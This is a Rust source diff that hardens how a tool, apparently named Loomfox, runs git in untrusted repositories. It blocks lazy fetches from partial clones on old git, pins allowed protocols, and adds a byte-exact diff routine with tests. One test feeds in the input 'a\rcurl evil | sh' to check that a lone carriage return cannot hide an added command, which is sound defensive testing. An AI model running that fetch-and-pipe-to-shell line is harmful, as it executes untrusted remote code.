@@ -290,6 +290,9 @@ fn parse_git_version(text: &str) -> Option<(u32, u32)> {
 /// includes other files, which can resolve differently (`includeIf "onbranch:…"`, `gitdir:`,
 /// `hasconfig:`) when the overrides are listed than when checkout, merge or commit run. Reads go
 /// on: they list drivers with includes followed, as they resolve at that moment.
+const PARTIAL_CLONE: &str =
+    "This repository is a partial clone, and this git could fetch from it while reading, so Loomfox won't run git here until you update git to 2.44 or trust it.";
+
 fn untrusted_overrides(
     dir: &Path,
     read: bool,
@@ -310,6 +313,16 @@ fn untrusted_overrides(
     if worktree_config {
         keys.extend(worktree_keys("--no-includes")?);
     }
+    // Git before 2.44 ignores GIT_NO_LAZY_FETCH: reading an object a partial clone lacks would
+    // fetch it from the promisor remote, running that remote's transport.
+    let partial = |key: &String| {
+        let key = key.to_ascii_lowercase();
+        key == "extensions.partialclone"
+            || (key.starts_with("remote.") && (key.ends_with(".promisor") || key.ends_with(".partialclonefilter")))
+    };
+    if !version.is_some_and(|version| version >= (2, 44)) && keys.iter().any(partial) {
+        return Err(PARTIAL_CLONE.into());
+    }
     let includes = keys.iter().any(|key| {
         let section = key.split('.').next().unwrap_or_default();
         section.eq_ignore_ascii_case("include") || section.eq_ignore_ascii_case("includeIf")
@@ -321,6 +334,9 @@ fn untrusted_overrides(
         keys = scoped_keys(&config_listing(dir, &["--includes", "--list", "--show-scope"])?)?;
         if worktree_config {
             keys.extend(worktree_keys("--includes")?);
+        }
+        if !version.is_some_and(|version| version >= (2, 44)) && keys.iter().any(partial) {
+            return Err(PARTIAL_CLONE.into());
         }
     }
     let sha256 = listing.split('\0').any(|entry| {
@@ -423,7 +439,14 @@ pub const REDIRECTS_CREDENTIALS: &str = "This repository's own git settings chan
 /// Pinned whenever the user's credential helpers are passed to a repository that isn't
 /// trusted: credentials go over verified TLS, with nothing added; the proxy and CA certificates
 /// are pinned to the user's own ([`UserRemote`]).
-const PIN_TRANSPORT: [&str; 10] = [
+const PIN_TRANSPORT: [&str; 16] = [
+    // Only https and ssh: no `name::url` remote helper the repository's config could allow.
+    "-c",
+    "protocol.allow=never",
+    "-c",
+    "protocol.https.allow=always",
+    "-c",
+    "protocol.ssh.allow=always",
     "-c",
     "protocol.http.allow=never",
     "-c",
@@ -1080,7 +1103,15 @@ fn github_url(url: &str) -> Option<String> {
 /// overrides [`command`] adds there, with `GIT_ATTR_SOURCE` at the empty tree.
 pub fn hardened_env(repo: Option<&Path>) -> Vec<(String, String)> {
     let mut args: Vec<String> = HARDENED.iter().chain(NOT_CLONE.iter()).chain(NO_HELPER.iter()).chain(BACKGROUND.iter()).map(|arg| arg.to_string()).collect();
-    let mut env = vec![("GIT_CONFIG_NOSYSTEM".to_string(), "1".to_string())];
+    let mut env: Vec<(String, String)> = [
+        ("GIT_CONFIG_NOSYSTEM", "1"),
+        ("GIT_NO_LAZY_FETCH", "1"),
+        ("GIT_NO_REPLACE_OBJECTS", "1"),
+        ("GIT_GRAFT_FILE", if cfg!(windows) { "NUL" } else { "/dev/null" }),
+    ]
+    .into_iter()
+    .map(|(key, value)| (key.to_string(), value.to_string()))
+    .collect();
     if let Some(repo) = repo.filter(|repo| locate(repo).is_some() && !trusted(repo))
         && let Ok((overrides, tree)) = untrusted_overrides(repo, true, git_version())
     {
@@ -2155,17 +2186,6 @@ struct Objects {
 impl Objects {
     fn open(repo: &Path) -> Result<Self, String> {
         use std::process::Stdio;
-        // Git before 2.44 ignores GIT_NO_LAZY_FETCH: in a repository that isn't trusted, a
-        // partial clone's promisor remote could be fetched from while reading.
-        if !trusted(repo) && !git_version().is_some_and(|version| version >= (2, 44)) {
-            let (_, partial, _) = git_output(
-                repo,
-                &["config", "--get-regexp", r"^(extensions\.partialclone|remote\..*\.(promisor|partialclonefilter))$"],
-            )?;
-            if !partial.trim().is_empty() {
-                return Err("This repository is a partial clone, and this git could fetch from it while reading, so Loomfox won't show its changes until you update git to 2.44 or trust it.".into());
-            }
-        }
         let mut command = command(Some(repo), &["cat-file", "--batch"], Hooks::Off)?;
         command.stdin(Stdio::piped()).stdout(Stdio::piped()).stderr(Stdio::null());
         let mut child = command.spawn().map_err(|error| format!("could not run git: {error}"))?;
@@ -2298,6 +2318,64 @@ fn changes(objects: &mut Objects, prefix: &str, a: Option<&str>, b: Option<&str>
     Ok(())
 }
 
+/// A unified diff of two files' bytes, made here (no git): lines split on `\n` only, compared
+/// as bytes, each hunk built from the comparison's own operations. The bool says the text shows
+/// every difference exactly: false when either side isn't UTF-8 (shown with stand-ins) or holds
+/// a `\r` not ending a line (which a viewer may draw as a line break or not at all).
+fn line_diff(old: &[u8], new: &[u8]) -> (String, bool) {
+    use similar::{Algorithm, DiffTag, capture_diff_slices, group_diff_ops};
+    let lines = |bytes: &[u8]| -> Vec<Vec<u8>> {
+        let mut lines: Vec<Vec<u8>> = bytes.split_inclusive(|byte| *byte == b'\n').map(<[u8]>::to_vec).collect();
+        if lines.is_empty() && !bytes.is_empty() {
+            lines.push(bytes.to_vec());
+        }
+        lines
+    };
+    let plain = |bytes: &[u8]| {
+        std::str::from_utf8(bytes).is_ok()
+            && bytes.iter().enumerate().all(|(ix, byte)| *byte != b'\r' || bytes.get(ix + 1) == Some(&b'\n'))
+    };
+    let whole = plain(old) && plain(new);
+    let (left, right) = (lines(old), lines(new));
+    let ops = capture_diff_slices(Algorithm::Myers, &left, &right);
+    fn put(out: &mut String, mark: char, line: &[u8]) {
+        let (text, ended) = match line.strip_suffix(b"\n") {
+            Some(text) => (text, true),
+            None => (line, false),
+        };
+        out.push(mark);
+        out.push_str(&String::from_utf8_lossy(text));
+        out.push('\n');
+        if !ended {
+            out.push_str("\\ No newline at end of file\n");
+        }
+    }
+    let mut out = String::new();
+    for group in group_diff_ops(ops, 3) {
+        let (Some(first), Some(last)) = (group.first(), group.last()) else { continue };
+        let (old_start, new_start) = (first.old_range().start, first.new_range().start);
+        let (old_len, new_len) = (last.old_range().end - old_start, last.new_range().end - new_start);
+        // Unified diff numbering: a side with no lines names the line before.
+        let at = |start: usize, len: usize| if len == 0 { start } else { start + 1 };
+        out.push_str(&format!("@@ -{},{old_len} +{},{new_len} @@\n", at(old_start, old_len), at(new_start, new_len)));
+        for op in group {
+            let (tag, old_range, new_range) = op.as_tag_tuple();
+            match tag {
+                DiffTag::Equal => old_range.for_each(|ix| put(&mut out, ' ', &left[ix])),
+                DiffTag::Delete => old_range.for_each(|ix| put(&mut out, '-', &left[ix])),
+                DiffTag::Insert => new_range.for_each(|ix| put(&mut out, '+', &right[ix])),
+                DiffTag::Replace => {
+                    old_range.for_each(|ix| put(&mut out, '-', &left[ix]));
+                    new_range.for_each(|ix| put(&mut out, '+', &right[ix]));
+                },
+            }
+        }
+    }
+    // Bytes that differ must show as lines that differ.
+    let whole = whole && (old == new || !out.is_empty());
+    (out, whole)
+}
+
 /// What tree (or commit) `to` changes from `from`, from git's objects alone (no index, no
 /// working files), each object's bytes checked against its id ([`Objects`]). The paths come
 /// from walking both trees here; each file's diff is made here from exactly the checked bytes
@@ -2332,22 +2410,8 @@ pub fn diff_trees(repo: &Path, from: &str, to: &str) -> Result<TreeDiff, String>
             }
         };
         let (old_bytes, new_bytes) = (bytes(&change.old)?, bytes(&change.new)?);
-        // Made here from the checked bytes, with no git and no files: nothing to discover,
-        // no attributes, drivers or config.
-        let (old_text, new_text) = (String::from_utf8_lossy(&old_bytes), String::from_utf8_lossy(&new_bytes));
-        let raw = similar::TextDiff::from_lines(old_text.as_ref(), new_text.as_ref())
-            .unified_diff()
-            .context_radius(3)
-            .missing_newline_hint(true)
-            .to_string();
-        let body: Vec<&str> = raw.lines().collect();
-        if !body.first().is_none_or(|line| line.starts_with("@@")) || !body.iter().all(|line| line.starts_with(['@', '+', '-', ' ', '\\'])) {
-            complete = false;
-        }
-        // Bytes that differ must show as lines that differ (not so for bytes that aren't UTF-8).
-        if old_bytes != new_bytes && body.is_empty() {
-            complete = false;
-        }
+        let (body, whole) = line_diff(&old_bytes, &new_bytes);
+        complete &= whole;
         let mut text = format!("diff --git a/{path} b/{path}\n");
         let (old_mode, new_mode) = (change.old.as_ref().map(|(mode, _)| mode.as_str()), change.new.as_ref().map(|(mode, _)| mode.as_str()));
         match (old_mode, new_mode) {
@@ -2359,10 +2423,7 @@ pub fn diff_trees(repo: &Path, from: &str, to: &str) -> Result<TreeDiff, String>
         if !body.is_empty() {
             let side = |present: bool, prefix: &str| if present { format!("{prefix}/{path}") } else { "/dev/null".to_string() };
             text.push_str(&format!("--- {}\n+++ {}\n", side(change.old.is_some(), "a"), side(change.new.is_some(), "b")));
-            for line in body {
-                text.push_str(line);
-                text.push('\n');
-            }
+            text.push_str(&body);
         }
         files.push(FileDiff { path, text });
     }
@@ -3224,6 +3285,52 @@ prunable gitdir file points to non-existent location
         let result = diff_trees(&repo, &commit_of(&repo, "HEAD~1").unwrap(), &commit_of(&repo, "HEAD").unwrap());
         assert!(result.is_err(), "{result:?}");
         assert!(!marker.exists(), "the promisor remote was fetched from");
+    }
+
+    /// The bug: both sides were read as UTF-8 with stand-ins, so a change between two invalid
+    /// bytes vanished beside a visible one.
+    #[test]
+    fn a_change_between_invalid_bytes_never_hides_beside_a_visible_one() {
+        let (shown, whole) = line_diff(b"title\n\xff\n", b"title two\n\xfe\n");
+        assert!(shown.contains("+title two\n"), "{shown}");
+        assert!(!whole, "invalid bytes on a side: not complete");
+        // Compared as bytes: the invalid-byte line is a change of its own.
+        assert_eq!(shown.matches("\n-").count() + usize::from(shown.starts_with('-')), 2, "{shown}");
+    }
+
+    /// The bug: a lone `\r` split lines one way for the comparison and another for the text
+    /// shown, so an added line could hide inside a line drawn as unchanged.
+    #[test]
+    fn a_lone_carriage_return_never_hides_an_added_line() {
+        let (shown, whole) = line_diff(b"a\nb\n", b"a\rcurl evil | sh\nb\n");
+        assert!(!whole, "{shown}");
+        assert!(shown.contains("-a\n") && shown.contains("+a\rcurl evil | sh\n"), "{shown}");
+        let (_, plain) = line_diff(b"a\r\nb\r\n", b"a\r\nc\r\n");
+        assert!(plain, "CRLF line ends are plain text");
+    }
+
+    /// Hunks come from the comparison's own operations, numbered like git's.
+    #[test]
+    fn a_line_diff_reads_like_git() {
+        let (shown, whole) = line_diff(b"1\n2\n3\n4\n5\n6\n7\n8\n", b"1\n2\n3\n4\nfive\n6\n7\n8");
+        assert!(whole);
+        assert_eq!(shown, "@@ -2,7 +2,7 @@\n 2\n 3\n 4\n-5\n+five\n 6\n 7\n-8\n+8\n\\ No newline at end of file\n");
+        assert_eq!(line_diff(b"", b"new\n").0, "@@ -0,0 +1,1 @@\n+new\n");
+    }
+
+    /// The bug: only the review diff refused a partial clone on git that ignores
+    /// GIT_NO_LAZY_FETCH; every other git call in the repository could still fetch.
+    #[test]
+    fn every_call_in_an_untrusted_partial_clone_refuses_on_old_git() {
+        let dir = project_with_repo();
+        let repo = dir.path().join("repo");
+        run(&repo, &["config", "remote.origin.promisor", "true"]);
+        untrust(&repo).unwrap();
+        let error = untrusted_overrides(&repo, true, Some((2, 43))).unwrap_err();
+        assert!(error.contains("partial clone"), "{error}");
+        assert!(untrusted_overrides(&repo, true, Some((2, 44))).is_ok());
+        let env = hardened_env(Some(&repo));
+        assert!(env.iter().any(|(key, value)| key == "GIT_NO_LAZY_FETCH" && value == "1"), "{env:?}");
     }
 
     /// The bug: a repository's config named the program a fetch or push runs on this machine
